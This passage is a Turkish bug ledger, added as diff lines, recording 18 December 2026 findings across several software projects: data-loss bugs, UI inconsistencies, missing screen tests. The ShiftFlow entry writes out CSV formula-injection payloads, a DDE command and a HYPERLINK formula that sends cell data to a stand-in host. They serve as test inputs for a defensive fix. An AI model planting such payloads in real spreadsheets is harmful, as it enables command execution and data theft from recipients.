+**Nerede:** depo **Ne oldu / Düzeltme:** Kesit SQL kaydıyla aynı; bilinçli ertelendi (kesit-sql.md soru 2).
+**Ne oldu:** Ekran testi ayarı yok (`tests/ekran/ekran.json`).
+**Kök neden:** Ön testte gözlem olarak kaydedildi; kök neden düzeltme sırasında yazılacak.
+**Nasıl yakalandı:** Kör test ön testi (ajan, 18 Aralık 2026).
+**Düzeltme:** Yok: kullanıcı kararı bekliyor (18 Aralık 2026 ön test soruları).
+**Kural:** 255/270.
+**Koruma:** otomatik değil: kurulunca ekran testi CI adımı.
+**Anahtar:** ekran testi
+
+### Kesit İstatistik: atölye ekranı üç farklı adla anılıyor
+**Etiket:** proje=kesit-istatistik · tarih=2026-12-18 · ciddiyet=orta · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `#lab/descriptive`: ekmek kırıntısı "Öğrenme alanı / İş problemi çöz", sayfa üstü "Temel analiz / Analiz çalışması", geri bağlantısı "Bütün analiz çalışmaları"; adres `#lab`
+**Ne oldu:** Aynı ekran "iş problemi", "analiz çalışması" ve (README'de) "34 tarayıcı atölyesi" diye anılıyor.
+**Kök neden:** Sürümler (V5–V10) birbirinin üstüne eklendi, adlar birleştirilmedi.
+**Nasıl yakalandı:** Yeni kullanıcı turu.
+**Düzeltme:** Önerilen: tek ad ("Atölye"); ürün kararı, değiştirilmedi.
+**Kural:** Aynı şey farklı adlarla görünmesin (kullanıcı tercihi).
+**Koruma:** otomatik değil: adlandırma kararı.
+**Anahtar:** adlandırma, tutarlılık
+
+### Kesit Excel: yedekten geri yükleme bu cihazdaki ilerlemeyi siliyor ve 125 ek alıştırmayı düşürüyor
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=statik
+**Nerede:** `docs/js/durum.js` › `iceAl`; İlerlemem › Yedekten geri yükle
+**Ne oldu:** Bu cihazda m2-d6 çözülmüşken eski bir yedek (yalnız m9-d1) yüklendi: m2-d6 kayboldu. Yedekteki `e1` alıştırması da geri gelmedi.
+**Kök neden:** `iceAl` yedeği ilerlemenin yerine koyuyordu (`D = temiz`); kardeş Kesit'ler birleştiriyor. Alıştırma kimliği süzgeci `/^a\d+$/`, ama 607 alıştırmanın 125'i `e` kimlikli.
+**Nasıl yakalandı:** Ön kontrol, kural 28 ("boş ya da eski cihaz çalışmayı ezdi"), Playwright ile yedek dosyası yüklendi.
+**Düzeltme:** `temizle` + `birlestir`: hiçbir şey silinmez, bu cihazdaki kayıt öncelikli; süzgeç `/^[a-z]\d+$/`.
+**Kural:** Yedekten yükleme birleştirir, silmez (kardeş Kesit'lerdeki kural); kimlik süzgeci içerikteki bütün kimlik biçimleriyle sınanır.
+**Koruma:** `tests/tarayici_on_test.py` › yedek bölümü, her PR'da (`test.yml` › tarayici-on-test). Eski kodda iki madde kırmızı.
+**Anahtar:** yedek, geri yükleme, ezme, kimlik süzgeci
+
+### Kesit Excel: i̇ki sekmede ilerleme kaybı
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `docs/js/durum.js` › `yaz()`, anahtar `kesit-excel-v1`
+**Ne oldu:** A sekmesinde çözülen alıştırma, B sekmesi başka bir alıştırmayı "Denetle" ile çözünce kayıttan silindi.
+**Kök neden:** `D` açılışta okunup tamamı yazılıyor; `storage` olayı dinlenmiyordu.
+**Nasıl yakalandı:** Playwright, tek bağlamda iki sayfa.
+**Düzeltme:** `storage` olayında `birlestir` (yazmadan); `sifirla` `sifirlandi` damgası bırakır, öbür sekme benimser.
+**Kural:** localStorage'da tam durum tutan her uygulama ikinci sekmeyi dinler ve birleştirir.
+**Koruma:** `tests/tarayici_on_test.py` › iki sekme, her PR'da.
+**Anahtar:** iki sekme, ilerleme kaybı
+
+### Kesit Excel: makro alanına yazılan kod yenilemede ve ders değişince kayboluyor
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=statik
+**Nerede:** `docs/js/makro-ui.js` (VBA düzenleyici); ızgaraya yazılan formüller de aynı
+**Ne oldu:** Makro alıştırmasına kod yazıldı, sayfa yenilendi: başlangıç koduna döndü, uyarı yok.
+**Kök neden:** Kod yalnız bellekte; Kesit SQL/Python/Power BI taslağı localStorage'da tutuyor, Excel tutmuyor.
+**Nasıl yakalandı:** Ön kontrol, kural 493/506 (yenile, dil değiştir, kopyala).
+**Düzeltme:** Bu PR'da yok, bilinçli ertelendi: taslak kaydı yeni bir depolama alanı (kurtarma katmanı ve yedek biçimi dahil) demek; soru 2.
+**Kural:** 493: yalnız bellekte tutan sayfa, veri varken yenilemede sorar ya da taslağı saklar.
+**Koruma:** otomatik değil: karar sonrası `tests/tarayici_on_test.py`'ye yenileme adımı eklenecek.
+**Anahtar:** taslak, yenileme, VBA
+
+### Kesit Excel: ekran testi ayarı yok (`tests/ekran/ekran.json`)
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** depo **Ne oldu / Düzeltme:** Kesit SQL kaydıyla aynı; bilinçli ertelendi (kesit-sql.md soru 2).
+**Ne oldu:** Ekran testi ayarı yok (`tests/ekran/ekran.json`).
+**Kök neden:** Ön testte gözlem olarak kaydedildi; kök neden düzeltme sırasında yazılacak.
+**Nasıl yakalandı:** Kör test ön testi (ajan, 18 Aralık 2026).
+**Düzeltme:** Yok: kullanıcı kararı bekliyor (18 Aralık 2026 ön test soruları).
+**Kural:** 255/270.
+**Koruma:** otomatik değil.
+**Anahtar:** ekran testi
+
+### Kesit Excel: soruda geçmeyen işlev şartı doğru çözümü reddediyor
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=orta · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `m9-d1` / e1 ("çevrilemiyorsa Kontrol et")
+**Ne oldu:** `=EĞER(ESAYIYSA(SAYIDEĞERİ(D3;",";"."));"";"Kontrol et")` sonucu doğru, "Bu alıştırmada EHATALIYSA işlevini kullanın" ile reddedildi; soru metninde EHATALIYSA yok (yalnız ipucunda).
+**Kök neden:** `gerekli: ["ISERROR"]` soruya yazılmamış.
+**Nasıl yakalandı:** Bağımsız çözüm.
+**Düzeltme:** Önerilen: soruya "EHATALIYSA ile" eklemek ya da şartı kaldırmak (içerik kararı).
+**Kural:** Yöntem şartı varsa soru metninde söylenir.
+**Koruma:** otomatik değil: `gerekli` işlevin soru metninde geçtiğini denetleyen içerik testi eklenebilir.
+**Anahtar:** yöntem şartı, soru metni
+
+### Kesit Excel: kendini çağıran makro İngilizce tarayıcı iletisi gösteriyor
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `docs/motor/vba.js` › `deyim`
+**Ne oldu:** `Sub Makro(): Makro: End Sub` → "Maximum call stack size exceeded".
+**Kök neden:** Yorumlayıcıda yordam çağrı derinliği sınırı yoktu; JS `RangeError` iletisi olduğu gibi gösteriliyordu. (İlk düzeltme iletiyi düzenli ifadeyle tanıyordu; CI'daki Node 26'da yığın dolu olduğu için düzenli ifadenin kendisi de "Stack overflow" verdi: yığın taşmasını yakalamak için taşmadan önce sayılmalı.)
+**Nasıl yakalandı:** Hoyrat VBA denemesi; ilk düzeltmenin hatası CI'da.
+**Düzeltme:** `VBA_SINIR.derinlik = 300`: 300 iç içe çağrıda "Yığın alanı yetersiz (hata 28): bir yordam kendini durmadan çağırıyor olabilir" (Excel'in çalışma zamanı hatası 28). 299 derinlikli özyinelemeli işlev doğru sonuç veriyor. `On Error Resume Next` varken VBA'daki gibi üst çerçevede yakalanıp makro biter; değiştirilmedi.
+**Kural:** Kullanıcıya giden hata iletisi Türkçe ve ne yapacağını söyler.
+**Koruma:** `tests/on-test.test.mjs` (`npm test`).
+**Anahtar:** VBA, özyineleme, ileti
+
+### Diyalog Atölyesi: demodan kurum kurulumuna bağlantı yoktu
+**Etiket:** proje=diyalog-atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `web/index.html` altbilgi
+**Ne oldu:** Demoda yalnız "Kaynak kod" bağlantısı vardı; kurum kiti (`kurulum/KURULUM.md`) demodan bulunmuyordu.
+**Kök neden:** Kurum kiti sonradan eklendi, arayüze yolu konmadı.
+**Nasıl yakalandı:** Yol haritası demo maddesi ("kurumumda kurmak istiyorum'a tek tıkla geçiliyor mu").
+**Düzeltme:** diyalog-atolyesi#59 (açık): altbilgide "Kurumunda kur" (EN "Install in your organisation").
+**Kural:** Demodan kurum kurulumuna tek tıkla geçilir (yol haritası demo maddesi).
+**Koruma:** Otomatik değil: bağlantının varlığı i18n denetiminden geçiyor ama hedefi denetlenmiyor.
+**Anahtar:** kurum kiti, demo, altbilgi
+
+### Diyalog Atölyesi: belgede test sayısı eskimişti
+**Etiket:** proje=diyalog-atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `README.md`, `docs/PROJE.md`
+**Ne oldu:** "48 test" yazıyordu; `npm test` 71 test koşuyor (DURUM.md doğru).
+**Kök neden:** Sayı elle yazılmış, test eklenince güncellenmemiş.
+**Nasıl yakalandı:** Belge sayısı ile komut çıktısının karşılaştırılması.
+**Düzeltme:** diyalog-atolyesi#59 (açık): 71.
+**Kural:** Belgedeki sayılar içerikle karşılaştırılır.
+**Koruma:** Otomatik değil: README test sayısını denetleyen betik yok (sayıyı belgeden kaldırmak daha kalıcı olur).
+**Anahtar:** README, test sayısı
+
+### Kıvılcım: anlam Eşi'nde zıt anlam turunda ikinci doğru cevap çeldirici çıkıyordu
+**Etiket:** proje=kivilcim-zihin-oyunlari · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `new-games.js` › `meaningRound`, `sozcukler.js`
+**Ne oldu:** "ZENGİN'in zıt anlamlısı hangisi?" turunda doğru cevap YOKSUL; FAKİR (YOKSUL'un eş anlamlısı) çeldirici olarak çıkabiliyor ve seçilince yanlış sayılıyordu. Aynısı TEMİZ→KİRLİ/PİS, GENÇ→YAŞLI/İHTİYAR, YAKIN→UZAK/IRAK; İngilizcede SMALL→BIG/LARGE, POOR→RICH/WEALTHY, CLEAN→DIRTY/FILTHY, COWARDLY→BRAVE/FEARLESS. Listede çift olarak geçmeyen yakın anlamlılar da çeldirici olabiliyordu: HIZLI/ÇABUK/SÜRATLİ, ZOR/GÜÇ ("güç" zor demek), FAST/QUICK/RAPID, BIG/HUGE/ENORMOUS, COWARDLY/SCARED/AFRAID.
+**Kök neden:** Çeldirici havuzundan yalnız sözcüğün kendi ilişkisi çıkarılıyordu; zıt görevde cevabın eşleri ve iki liste arasındaki geçiş hesaba katılmıyordu.
+**Nasıl yakalandı:** Bütün tur biçimlerini bağımsız tanımla tarayan betik (`/tmp/kiv-x/anlam.cjs`).
+**Düzeltme:** kivilcim-zihin-oyunlari#28 (açık): `anlamYasakli(görev, sözcük)` (sözcük takımında tek yer) zıt görevde sözcüğün ve eşlerinin zıtlarını ve onların eşlerini, eş görevde geçişli eş kümesini çeldiriciden çıkarır; `BENZER` yakın anlamlı grupları iki dilde. Zıt görevin bilinçli tuzağı (sözcüğün eş anlamlısı, düzey 7+) korunur.
+**Kural:** Üretilen soruda örneklere uyan bütün kurallar taranır (defter #29); iki ilişki listesi birlikte kullanılıyorsa geçişleri de taranır.
+**Koruma:** `tests/anlam_test.cjs` (CI, "Anlam Eşi tek doğru cevap") ve `tests/ekran/ekran.json` › esit › "Anlam Eşi: çeldirici havuzunda ikinci doğru cevap yok"; eski kodda ikisi de kırmızı.
+**Anahtar:** Anlam Eşi, eş anlam, zıt anlam, iki doğru cevap, çeldirici
+
+### Kıvılcım: arayüzlü depoda ekran testi (tests/ekran/ekran.json) yoktu
+**Etiket:** proje=kivilcim-zihin-oyunlari · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `tests/ekran/`
+**Ne oldu:** Ortak ekran testi bu depoya hiç eklenmemişti; ilk koşuda 13 bulgu verdi (aşağıdaki taşma ve dil bulguları).
+**Kök neden:** Proje 15 Aralık'ta "tamamlandı" sayıldığı için ekran testi yayılımına girmemiş.
+**Nasıl yakalandı:** Ön kontrol (defter #10, #52, #255).
+**Düzeltme:** kivilcim-zihin-oyunlari#28 (açık): `tests/ekran/` (ortak araç kopyası + `ekran.json`: oyun sayısının üç kaynakta eşitliği, Anlam Eşi, iki dilde sayılar, 6 ekranın düzeni, ilerleme yedeği dosyası, tohumlu rastgele dolaşma kuralları; sayı/yazı/form alanı olmayan bölümler gerekçesiyle `yok`) ve CI adımı.
+**Kural:** Arayüzlü depoda `tests/ekran/ekran.json` yoksa bulgudur (defter #10).
+**Koruma:** `kivilcim-zihin-oyunlari/.github/workflows/kontroller.yml` › "Ekran testleri", her PR'da.
+**Anahtar:** ekran testi, kapsam, CI
+
+### Kıvılcım: i̇ngilizce Tahmin Ustası kartında Türkçe sayı yazımı
+**Etiket:** proje=kivilcim-zihin-oyunlari · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `new-games.js` › oyun kartı çizimi (estimate)
+**Ne oldu:** İngilizce kütüphanede "48 × 21 ≈ 1.000" yazıyordu (İngilizcede bir nokta sıfır sıfır sıfır).
+**Kök neden:** Çizimdeki sayı sabit yazılmış.
+**Nasıl yakalandı:** Ekran testi `dil` (Türkçede 1000, İngilizcede 1 okundu).
+**Düzeltme:** kivilcim-zihin-oyunlari#28 (açık): İngilizcede "1,000".
+**Kural:** Sayı yazımı arayüz dilinden gelir; çizimdeki sabit sayı da.
+**Koruma:** `tests/ekran/ekran.json` › dil › "Oyun kütüphanesi", her PR'da.
+**Anahtar:** sayı biçimi, İngilizce, binlik ayırıcı
+
+### Kıvılcım: README'de oyun sayısı iki yerde farklı görünüyordu
+**Etiket:** proje=kivilcim-zihin-oyunlari · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `README.md` (İngilizce sürüm bölümü)
+**Ne oldu:** Giriş "50 kısa oyun", denetim maddesi "54 oyun" diyordu; 54, arşivdeki 4 oyunu da sayan İngilizce testinin sayısı.
+**Kök neden:** Bağlamsız sayı.
+**Nasıl yakalandı:** Belge sayısı ile katalog karşılaştırması.
+**Düzeltme:** kivilcim-zihin-oyunlari#28 (açık): "arşivdeki 4 oyun dahil 54 oyun".
+**Kural:** Belgedeki sayılar içerikle karşılaştırılır.
+**Koruma:** `tests/ekran/ekran.json` › esit › "Oyun sayısı" yan menü, kütüphane ve katalogu eşitler; README otomatik değil.
+**Anahtar:** README, oyun sayısı
+
+### Ünite Atölyesi: arayüzlü depoda ekran testi yoktu
+**Etiket:** proje=unite-atolyesi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `testler/ekran/`
+**Ne oldu:** Depoda yalnız elle koşan Playwright testleri vardı; ortak ekran testi yoktu.
+**Kök neden:** Kişisel yapıt olduğu için ekran testi yayılımına girmemiş (envanterde ajan muafiyeti var).
+**Nasıl yakalandı:** Ön kontrol (defter #10, #52).
+**Düzeltme:** unite-atolyesi#3 (açık): `testler/ekran/` ve `denetim.yml` › `ekran` işi (kitap kartı soru sayısı = kitap verisi, beş ekranın düzeni, tohumlu dolaşmada `undefined/NaN`).
+**Kural:** Arayüzlü depoda `tests/ekran/ekran.json` yoksa bulgudur (defter #10).
+**Koruma:** `unite-atolyesi/.github/workflows/denetim.yml` › `ekran`, her gönderimde.
+**Anahtar:** ekran testi, kapsam, CI
+
+### Ünite Atölyesi: PDF okuma hatası kullanıcıya pdf.js'in İngilizce iletisiyle gösteriliyor
+**Etiket:** proje=unite-atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Yeni kitap ekle › PDF seçimi
+**Ne oldu:** Sahte PDF'te "PDF okunamadı: Invalid PDF structure.", boş dosyada "…The PDF file is empty, i.e. its size is zero bytes." yazıyor; ret doğru, ileti yarı İngilizce.
+**Kök neden:** Kütüphane hata metni olduğu gibi ekleniyor.
+**Nasıl yakalandı:** Dosya alanına elle sahte/boş PDF verildi.
+**Düzeltme:** Yapılmadı (düşük, kişisel uygulama).
+**Kural:** Kullanıcıya giden ret iletisi arayüz dilinde ve ne yapacağını söyler.
+**Koruma:** Otomatik değil.
+**Anahtar:** PDF, hata iletisi, pdf.js Not (bulgu değil): hoyrat maymun bölümü Python ünitesinden gezinirken ekranda "null" gördü; kaynak, Python kitabının JSON bölümünün sayfa metni ("None null" eşlemesi). Ekran testindeki kural bu yüzden yalnız `undefined/NaN` arar.
+
+### Sitenin kendi ekran testi (tests/ekran/ekran.json) yok
+**Etiket:** proje=ysfdurak.com · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=statik
+**Nerede:** depo kökü (`araclar/portfoy/kapsam.py` bu dosyayı arar)
+**Ne oldu:** Site arayüzlü olduğu hâlde ortak ekran testi ayarı yok. Yerine `scripts/test_sayfa_davranisi.py` (14 tarayıcı testi) hesaplayıcıları ve telefon düzenini deniyor; bu gece bulunan taşmayı ise yakalamıyordu (hoyrat buldu).
+**Kök neden:** Ortak araç bu depoda yazıldı, kendi sitesine ayar yazılmadı.
+**Nasıl yakalandı:** Ön kontrol (defter #10).
+**Düzeltme:** Yapılmadı: hangi testin standart sayılacağı kullanıcıya soruluyor (Sorular 1). Bu gece kullanılan taslak ayar: `/tmp/site-x/ekran.json` (11 sayfa).
+**Kural:** Arayüzlü depoda `tests/ekran/ekran.json` yoksa bulgudur (defter #10).
+**Koruma:** Karar sonrası.
+**Anahtar:** ekran testi, kapsam, site
+
+### ShiftFlow: kaynak dosyadaki "=" ile başlayan metin Excel çıktısında çalışan formül oluyordu
+**Etiket:** proje=ShiftFlow · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `shiftflow/engine/excel_out.py` › `_write_table` (veri ve başlık hücreleri), `_add_notes_sheet`, `_add_info_sheet`; iki arayüz de (masaüstü `Session.export`, demo `sfweb.export`) aynı yoldan yazar.
+**Ne oldu:** CSV hücresindeki `=cmd|' /C calc'!A0` ve `=HYPERLINK("http://x.test/?"&A1,"tikla")` çıktı kitabında `data_type='f'` (formül) olarak yazıldı; Excel açınca DDE ya da dış bağlantı formülü çalışır, raporu alan kişi tıklayınca A1'deki veri dış adrese gider.
+**Kök neden:** openpyxl "=" ile başlayan her dizeyi formül sayar; veriden gelen metin ile bilerek yazılan formül (SUBTOTAL, "Excel'de hesaplanacak sütun") aynı `ws.cell(value=...)` yolundan geçiyordu.
+**Nasıl yakalandı:** BRIEF-GECE B sınıfı maddesi; `=cmd|`, `=HYPERLINK`, `+`, `-`, `@` ile başlayan hücreli CSV motordan ve demodan Excel'e aktarılıp hücre türü okundu.
+**Düzeltme:** `_metin()` yardımcısı veriden gelen "=" ile başlayan metni `data_type='s'` yapar (içerik aynen kalır); veri, sütun adı, Uyarılar ve Rapor bilgisi hücreleri bundan geçer. SUBTOTAL ve formül sütunu ayrı yoldan yazıldığı için çalışmaya devam eder. `+ - @` xlsx'te formül sayılmaz (CSV çıktısı yok), dokunulmadı.
+**Kural:** Kullanıcı verisini Excel'e yazan her yolda "=" ile başlayan metin metin olarak yazılır; bilerek yazılan formül ayrı bir yoldan geçer ve testte ikisi yan yana denenir.
+**Koruma:** `tests/test_on_test_18_ara.py` › `test_csv_hucresindeki_formul_ciktida_metin_kalir`, `test_sutun_adindaki_formul_metin_kalir_toplam_formulu_calisir` (eski kodda ikisi de kırmızı), her PR'da.
+**Anahtar:** formül enjeksiyonu, CSV injection, DDE, HYPERLINK, openpyxl, data_type
+
+### ShiftFlow: `tests/ekran/ekran.json` yok; ortak ekran testinin sekiz sorusu hiç sorulmuyor
+**Etiket:** proje=ShiftFlow · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `tests/ekran/` (yalnız `hoyrat.json` var); `tests/ekran/ekran_testleri.py` şablondan eski (dar yazı alanı denetimi eksik).
+**Ne oldu:** Hoyrat haftalık koşuyor ama `ekran_testleri.py` (eşitlik, TR/EN sayı eşitliği, geçersiz girdi, taslak, düzen, boş form, indirilen dosya) hiçbir iş akışında koşmuyor; ayar dosyası olmadığı için koşsa da "eksik bölüm" der.
+**Kök neden:** Hoyrat eklenirken yalnız onun ayarı yazıldı.
+**Nasıl yakalandı:** BRIEF adım 7, dosya listesi.
+**Düzeltme:** Bu PR'da yapılmadı, bilinçli ertelendi: ayar her bölüm için ekran seçimi ve beklenen değer ister (Destek Merkezi'nde de ayrı PR'a bırakıldı); 3 ekranlık demoda yarım saatlik iş. Projenin kendi Playwright testleri (`test_web_*.py`, 35 civarı) dil, düzen ve indirilen dosyanın büyük kısmını zaten kapsıyor.
+**Kural:** Ekran testi şablonu eklenen her projede `ekran.json` da yazılır ve CI'da koşar; kopya şablonla eşit tutulur.
+**Koruma:** Otomatik değil: `araclar/portfoy/kapsam.py`'nin ekran testi listesine bağlanmalı (merkezde).
+**Anahtar:** ekran testi, ekran.json, eksik koruma
+
+### ShiftFlow: formülde taşan sayı (1e308 × 10) sessizce boş hücre oluyor
+**Etiket:** proje=ShiftFlow · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `shiftflow/engine/expression.py` (Hesapla adımı).
+**Ne oldu:** `[A]*[B]` A=1e308, B=10 için sonuç NaN (boş) yazıldı, adım "tamam" kaldı; sıfıra bölme ise ayrıca sayılıyor.
+**Kök neden:** Sonsuz sonuç NaN'a çevriliyor, sıfıra bölme gibi sayılmıyor.
+**Nasıl yakalandı:** Hoyrat değerleri (`1e308`) motorda denendi.
+**Düzeltme:** Yapılmadı (sahada olmayacak büyüklük); istenirse sıfıra bölme notuna "sayı çok büyük" eklenir.
+**Kural:** Sonucu boşaltan her hesap kullanıcıya nedenini söyler.
+**Koruma:** Yok (düşük, düzeltilmedi).
+**Anahtar:** taşma, inf, NaN, 1e308
+
+### Bütçe Sapması: defterde "düzeltildi" yazan 16 Aralık kayıtlarının düzeltmesi ana dalda yok (PR #49 iki gündür açık)
+**Etiket:** proje=butce-sapmasi-rapor-otomasyonu · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Hata defteri #148, #149, #150, #154 (kritik), #151, #152, #153 (yüksek), #501–#503; korumaları `python/tests/test_eksik_veri.py`, `python/tests/test_sonuc.py`, `tools/demo_tarayici_test.py`, `tools/sonuc_dogrula.py`; hepsi yalnız `claude/cok-gozlu-16-ara` dalında (PR #49, 16 Aralık 02:00'de açıldı).
+**Ne oldu:** Defter bu hataları düzeltilmiş ve korunuyor gösteriyor; ana dalda (ve canlı demoda) eksik kaynakta "bütçe aşımı yok" yazısı, açıklamanın dört yoldan kaybolması, demonun yenilemede kaydı kaybetmesi ve "Tümü" süzgecinin ekranla hesapta farklı anlamı hâlâ var. Sonraki iki PR (#50, #51) #49'un üstünden geçip birleşti.
+**Kök neden:** Çok gözlü tarama PR'ı CI yeşil olduğu hâlde birleştirilmedi; deftere yazım PR'ın açılmasıyla yapıldı, birleşmesiyle değil. Zimmet #318 ile aynı örüntü (tekrar).
+**Nasıl yakalandı:** Ön kontrol: kendi kayıtlarının Koruma satırındaki dosyalar `origin/main`'de arandı, 4 dosya yok; `gh api pulls?state=open`.
+**Düzeltme:** Yapılmadı (birleştirme bu görevde yasak). #49 ana dalla çakışmasız (`mergeable_state: clean`), CI 11/11 yeşil; birleşik hâl yerelde 151 Python testi + hoyrat seri/maymun ile denendi. Soru 1.
+**Kural:** Defterdeki "düzeltildi" kaydı, düzeltme ana dala girince kesinleşir; ön kontrol her kaydın Koruma dosyasını ana dalda arar.
+**Koruma:** Otomatik değil; önerim `tools/hata-defteri-kontrol.py`'ye "Koruma satırındaki proje dosyası ana dalda var mı" denetimi (merkezde, proje klonları gerektirir).
+**Anahtar:** birleşmemiş PR, ana dal, hata defteri, tekrar, Zimmet #318
+
+### Bütçe Sapması: `python/tests/ekran/ekran.json` yok; ortak ekran testi koşmuyor
+**Etiket:** proje=butce-sapmasi-rapor-otomasyonu · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `python/tests/ekran/` (yalnız `hoyrat.json`, `hoyrat.py`, `ekran_testleri.py`).
+**Ne oldu:** `ekran_testleri.py`'nin sekiz sorusu (eşitlik, TR/EN, geçersiz girdi, taslak, düzen, boş form, indirilen dosya, rastgele) hiçbir iş akışında koşmuyor. #49'daki `tools/demo_tarayici_test.py` bunların bir kısmını (yenileme, dil, telefon genişliği) projeye özel olarak kapsıyor.
+**Kök neden:** Hoyrat eklenirken yalnız onun ayarı yazıldı (ShiftFlow ve Sırdaş'ta da aynı).
+**Nasıl yakalandı:** BRIEF adım 7.
+**Düzeltme:** Bilinçli ertelendi: #49 birleşmeden ekran seçimi yapmak çakışma doğurur; 9 ekranlık ayar ayrı PR.
+**Kural:** Ekran testi şablonu eklenen her projede `ekran.json` da yazılır ve CI'da koşar.
+**Koruma:** Otomatik değil (merkezde `kapsam.py`'ye bağlanmalı).
+**Anahtar:** ekran testi, ekran.json, eksik koruma
+
+### Bütçe Sapması: ekranda "Bütçe − gerçekleşen", raporun Yönetici Özeti'nde "Gerçekleşen − bütçe"; aynı fark iki işaretle
+**Etiket:** proje=butce-sapmasi-rapor-otomasyonu · tarih=2026-12-18 · ciddiyet=orta · bulan=kor-test-yeni-kullanici · uygulanir=hepsi
+**Nerede:** Uygulama Genel durum kartı ("Bütçe − gerçekleşen −8,44 Milyon TL", "Bütçe sapma oranı −0,25%") ↔ rapor `Yönetici Özeti` ("Gerçekleşen − bütçe (TL) 8.444.410,18", "Sapma oranı 0,245 %", "Yön Aleyhte").
+**Ne oldu:** Yeni kullanıcı ekranda eksi, rapor ilk sayfasında artı görüyor; ikisi de etiketli ve doğru, ama sunumda "−8,44 mi +8,44 mü" sorusu çıkar.
+**Kök neden:** Bilinçli: `docs/ORTAK_KARARLAR.md` "Sapma yönü gerçekleşen − bütçe; eski sayfalarda Bütçe − gerçekleşen geriye dönük uyum için korunur".
+**Nasıl yakalandı:** Yeni kullanıcı turu, ekran ile raporun geri okunan değeri yan yana.
+**Düzeltme:** Yapılmadı (ürün kararı). Soru 2.
+**Kural:** Aynı büyüklük iki yüzde farklı işaretle gösterilecekse yön sözcüğü (Lehte/Aleyhte) ikisinde de sayının yanında durur.
+**Koruma:** Yok (karar bekliyor).
+**Anahtar:** işaret, sapma yönü, Lehte, Aleyhte, geriye dönük uyum
+
+### Sırdaş: #32 ile #34 aynı adlı `decodeText`'i farklı dönüşle ekledi; naif birleşimde bütün metin dosyaları boş maskelenirdi
+**Etiket:** proje=sirdas · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `src/core.js` › `decodeText` (iki tanım), `mcp/islemler.mjs` › `oku`/`okuMetin`, `src/app.js` › `textOf`/`fileText`.
+**Ne oldu:** #34 `decodeText(bytes) → string` (NUL baytlı dosyayı `not_text` ile reddeder), #32 `decodeText(bytes) → { text, enc }`. Git yalnız dışa aktarma satırında çakışma verdi; iki işlev gövdesi de sessizce birleşti. Aynı kapsamda iki `function decodeText` olunca sonraki (#34'ünki, metin döndüren) kazanır; #32'nin `S.decodeText(...).text` çağrıları `undefined` alır, MCP ve web CSV/JSON/metin dosyasını boş ya da hatalı işlerdi. MCP'de #34'ün `oku(file, enc)` dalı ölü koda dönüştü, metin olmayan dosyanın anlaşılır reddi kayboldu.
+**Kök neden:** Paralel iki dalın aynı adlı yardımcıyı farklı sözleşmeyle eklemesi; çakışma işaretinin yalnız bir satırda çıkması.
+**Nasıl yakalandı:** Çakışma çözerken `grep -n decodeText` ile bütün tanım ve çağrılar listelendi.
+**Düzeltme:** sirdas#35: tek `decodeText` (#32'nin `{ text, enc }` sözleşmesi) + #34'ün NUL denetimi; MCP `okuMetin` `not_text`'i "metin dosyası değil ya da bozuk" iletisine çevirir; `app.js`'te #34'ün 100.000 karakter ekran kesmesi #32'nin belirsiz sayı düğmeleriyle birlikte.
+**Kural:** Birleşmede aynı adlı bir işlev iki dalda eklenmişse çakışma işareti beklemeden bütün tanım ve çağrılar aranır; tek sözleşme seçilir ve öbür dalın testleri ona uyarlanır.
+**Koruma:** `mcp/sunucu.test.mjs` › "MCP: Türkçe Excel CSV'si (Windows-1254) adı tanır; metin olmayan .csv anlaşılır iletiyle reddedilir" (#32'nin kodunda kırmızı, birleşikte yeşil); `test/core.test.js` › "metin dosyası kodlaması…" (`.text` ve `not_text`; naif birleşimde kırmızı), her PR'da.
+**Anahtar:** sessiz birleşme, aynı adlı işlev, decodeText, sözleşme, not_text
+
+### Sırdaş: #32'nin geri açması uzun yanıtta karesel büyüyordu; 200.000 satırlık yanıt CSV'si ekranı 20 dakika kilitledi
+**Etiket:** proje=sirdas · tarih=2026-12-18 · ciddiyet=yuksek · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `src/core.js` › `amountsIn` (`hit`: her sayı için bütün tarih/kod aralıklarını `bad.some` ile dolaşma) ve `shiftDates` (`free`: her tarih için bütün bulunmuşları `out.some` ile dolaşma); yalnız #32'de (ana daldaki 1.2.8'de bu ayrıştırma yok).
